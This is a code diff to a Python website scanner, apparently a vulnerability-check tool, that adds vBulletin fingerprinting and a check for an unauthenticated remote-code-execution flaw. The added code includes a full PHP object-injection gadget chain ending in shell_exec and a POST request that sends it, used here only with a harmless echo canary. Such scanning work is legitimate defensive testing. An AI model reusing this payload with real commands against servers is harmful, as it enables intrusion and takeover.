@@ -1,4 +1,5 @@
-"""CMS check packs (Reconix proof-only pack): WordPress, Joomla, Drupal.
+"""CMS check packs (Reconix proof-only pack): WordPress, Joomla, Drupal,
+vBulletin.
 
 HONESTY RULE, enforced structurally: a version number alone NEVER
 becomes a ctx.findings vulnerability. Version claims and plugin/theme
@@ -21,8 +22,10 @@ common plugin/theme paths. Stdlib only.
 
 Integration entry point: cms_scan(ctx, base, pages=None).
 """
+import base64
 import json
 import re
+import secrets
 import urllib.parse
 
 WP_PLUGINS = ("akismet", "contact-form-7", "woocommerce", "jetpack",
@@ -57,7 +60,7 @@ SECRET_MARKERS = ("DB_PASSWORD", "DB_USER", "define(", "password",
 def detect_cms_from_text(body, headers=None):
     """Pure detection from one page body (+ optional headers dict).
     Returns (cms, confidence, signals) with cms in
-    wordpress|joomla|drupal|''."""
+    wordpress|joomla|drupal|vbulletin|''."""
     body = body or ""
     signals = []
     if re.search(r"wp-content|wp-includes|wp-json|/wp-login", body):
@@ -73,6 +76,8 @@ def detect_cms_from_text(body, headers=None):
             return "joomla", "high", signals
         if "drupal" in gen:
             return "drupal", "high", signals
+        if "vbulletin" in gen:
+            return "vbulletin", "high", signals
     if re.search(r"/media/system/js|com_content|option=com_", body):
         signals.append("Joomla media/component reference")
         return "joomla", "medium", signals
@@ -80,6 +85,10 @@ def detect_cms_from_text(body, headers=None):
                  body):
         signals.append("Drupal sites/settings reference")
         return "drupal", "medium", signals
+    if re.search(r"powered by vbulletin|clientscript/vbulletin|"
+                 r"vbulletin-core\.js", body, re.I):
+        signals.append("vBulletin reference")
+        return "vbulletin", "medium", signals
     if signals:
         return "wordpress", "medium", signals
     return "", "none", signals
@@ -109,7 +118,8 @@ def extract_drupal_modules(body):
 
 def _version_from_generator(body):
     m = re.search(r'<meta[^>]+name=["\']generator["\'][^>]+content='
-                  r'["\'](?:WordPress|Joomla!|Drupal)\s+([0-9][0-9a-zA-Z.\-]*)'
+                  r'["\'](?:WordPress|Joomla!|Drupal|vBulletin)'
+                  r'\s+([0-9][0-9a-zA-Z.\-]*)'
                   r'["\']', body or "", re.I)
     return m.group(1) if m else None
 
@@ -468,6 +478,139 @@ def drupal_installer_check(ctx, base, cms, version=None):
         return  # one finding per site; the second path adds nothing
 
 
+# ------------------------------------------------ vBulletin RCE (4.7)
+
+# vBulletin unauthenticated RCE ("vBulletin2Shell", CVE-2026-137330,
+# CVSS 3.1 9.8 / 4.0 9.3, disclosed 1 Dec 2026 by Duarte Santos, fixed
+# 19 Nov 2026 in 6.2.2 / 6.2.3 / 6.2.4 Patch Level 1): PHP object
+# injection (CWE-502) in BBCode attachment settings — a guest POST to
+# /ajax/render/contententry_editor reaches unserialize() in
+# includes/vb5/template/bbcode.php with no class restriction, and the
+# bundled Guzzle classes turn the crafted object into shell_exec().
+# The version banner CANNOT tell a patched build from an unpatched one
+# (the generator tag shows no patch level), so a version match alone is
+# never a finding here. The proof is a harmless canary command
+# (echo <random token>): on an unpatched install the server runs it and
+# returns the output base64-encoded inside an "Undefined constant"
+# error in the JSON reply; on a patched install unserialize() refuses
+# objects and nothing runs. The payload below is the published PoC
+# with only the command string replaced — verified byte-for-byte
+# against the researcher's write-up (vbulletin2shell.com) in the
+# test suite.
+_VB_PAYLOAD_TEMPLATE = (
+    'a:2:{i:0;O:32:"vB_Mail_Transport_PhpMailer_Smtp":0:{}'
+    'i:1;O:31:"GuzzleHttp\\Cookie\\FileCookieJar":4:{'
+    's:36:"\x00GuzzleHttp\\Cookie\\CookieJar\x00cookies";a:0:{}'
+    's:39:"\x00GuzzleHttp\\Cookie\\CookieJar\x00strictMode";b:0;'
+    's:41:"\x00GuzzleHttp\\Cookie\\FileCookieJar\x00filename";'
+    'O:26:"GuzzleHttp\\Psr7\\PumpStream":5:{'
+    's:34:"\x00GuzzleHttp\\Psr7\\PumpStream\x00source";a:2:{'
+    'i:0;O:23:"GuzzleHttp\\HandlerStack":3:{'
+    's:32:"\x00GuzzleHttp\\HandlerStack\x00handler";s:@@LEN@@:"@@CMD@@";'
+    's:30:"\x00GuzzleHttp\\HandlerStack\x00stack";a:3:{'
+    'i:0;a:1:{i:0;s:8:"constant";}'
+    'i:1;a:1:{i:0;s:13:"base64_encode";}'
+    'i:2;a:1:{i:0;s:10:"shell_exec";}}'
+    's:31:"\x00GuzzleHttp\\HandlerStack\x00cached";N;}'
+    'i:1;s:7:"resolve";}'
+    's:32:"\x00GuzzleHttp\\Psr7\\PumpStream\x00size";N;'
+    's:35:"\x00GuzzleHttp\\Psr7\\PumpStream\x00tellPos";i:0;'
+    's:36:"\x00GuzzleHttp\\Psr7\\PumpStream\x00metadata";N;'
+    's:34:"\x00GuzzleHttp\\Psr7\\PumpStream\x00buffer";'
+    'O:28:"GuzzleHttp\\Psr7\\BufferStream":2:{'
+    's:33:"\x00GuzzleHttp\\Psr7\\BufferStream\x00hwm";i:16384;'
+    's:36:"\x00GuzzleHttp\\Psr7\\BufferStream\x00buffer";s:0:"";}}'
+    's:52:"\x00GuzzleHttp\\Cookie\\FileCookieJar\x00storeSessionCookies";'
+    'b:0;}}')
+_VB_ERROR_RE = re.compile(r'Undefined constant\s+\\?"([A-Za-z0-9+/=]+)\\?"')
+
+
+def _vbulletin_payload(cmd):
+    """The published vBulletin2Shell gadget chain with `cmd` as the
+    command the chain runs. `cmd` is ASCII (echo + canary), so the PHP
+    serialized length is its plain length. Plain .replace() — the
+    payload is full of braces, so str.format() would choke on them."""
+    return _VB_PAYLOAD_TEMPLATE.replace("@@LEN@@", str(len(cmd))).replace(
+        "@@CMD@@", cmd)
+
+
+def _vbulletin_canary_proof(body, canary):
+    """The base64 token from the response, but ONLY when it decodes to
+    exactly the canary (echo adds a trailing newline). A server that
+    merely reflects the request, or that ran a different command, can
+    never produce this value. Returns the token or None."""
+    for m in _VB_ERROR_RE.finditer(body or ""):
+        try:
+            decoded = base64.b64decode(m.group(1), validate=True)
+            decoded = decoded.decode("utf-8", errors="replace")
+        except Exception:
+            continue
+        if decoded == canary or decoded == canary + "\n":
+            return m.group(1)
+    return None
+
+
+def vbulletin_rce_check(ctx, base, cms, version=None):
+    """vBulletin unauthenticated RCE (CVE-2026-137330). Never raises.
+
+    Only runs when the site was fingerprinted as vBulletin. One
+    unauthenticated POST to /ajax/render/contententry_editor carrying
+    the published gadget chain with a harmless canary command
+    (echo <random token>): the command has no side effects — it prints
+    one random word and nothing else. A finding needs that exact word
+    back from the server, base64-decoded from the "Undefined constant"
+    error. A patched install, a non-vBulletin site, or a missing
+    endpoint returns an ordinary page and never flags. The two sibling
+    flaws from the same patch (CVE-2026-137328 / CVE-2026-137329,
+    private-message and search disclosure) are NOT probed: proving
+    them would mean reading other users' private messages.
+    """
+    if cms != "vbulletin":
+        return
+    F = ctx.findings
+    parts = urllib.parse.urlsplit(base or "")
+    root = f"{parts.scheme}://{parts.netloc}"
+    if not parts.netloc:
+        return
+    canary = "RXPR0VB" + secrets.token_hex(3).upper()
+    payload = _vbulletin_payload(f"echo {canary}")
+    url = root + "/ajax/render/contententry_editor"
+    try:
+        r = ctx.client.fetch(
+            url, method="POST",
+            data={"editPost": "1",
+                  "conversation[rawtext]": "[ATTACH=CONFIG]n1[/ATTACH]",
+                  "conversation[attachments][0][nodeid]": "1",
+                  "conversation[attachments][0][settings]": payload},
+            headers={"X-Requested-With": "XMLHttpRequest"})
+    except Exception:
+        return
+    token = _vbulletin_canary_proof(r.body, canary)
+    if not token:
+        return
+    ver = ""
+    if version:
+        ver = version.get("version") or ""
+    F.add("Critical",
+          "vBulletin Unauthenticated RCE — PHP Object Injection "
+          "(CVE-2026-137330)",
+          url,
+          "A visitor with no login can run operating-system commands "
+          "on this forum server (vBulletin2Shell, CVE-2026-137330, "
+          "CVSS 9.8). The proof is a harmless echo command the server "
+          "itself ran and returned: the request asked for one random "
+          "word and the reply carried exactly that word back, encoded. "
+          "Upgrade vBulletin to 6.2.2, 6.2.3 or 6.2.4 Patch Level 1 "
+          "(or newer), and until then block POSTs to "
+          "/ajax/render/contententry_editor at the WAF. "
+          f"Forum version shown: {ver or 'unknown'}.",
+          proof=f"POST contententry_editor ran 'echo {canary}' — "
+                f"reply carried base64 '{token}' decoding to the canary",
+          confidence="Confirmed",
+          cwe="CWE-502",
+          dedupe_key=("cve", "CVE-2026-137330", "rce"))
+
+
 def cms_scan(ctx, base, pages=None):
     """Detect the CMS, then run version detection (advisory),
     enumeration (advisory), and the proven weak-spot checks.
@@ -504,6 +647,14 @@ def cms_scan(ctx, base, pages=None):
     if cms == "drupal":
         try:
             drupal_installer_check(ctx, base, cms, version)
+        except Exception:
+            pass
+    # vBulletin unauthenticated RCE (CVE-2026-137330): a PROVEN
+    # canary command the server itself ran — never a version claim,
+    # because the banner shows no patch level. Guarded the same way.
+    if cms == "vbulletin":
+        try:
+            vbulletin_rce_check(ctx, base, cms, version)
         except Exception:
             pass
     advisories = []
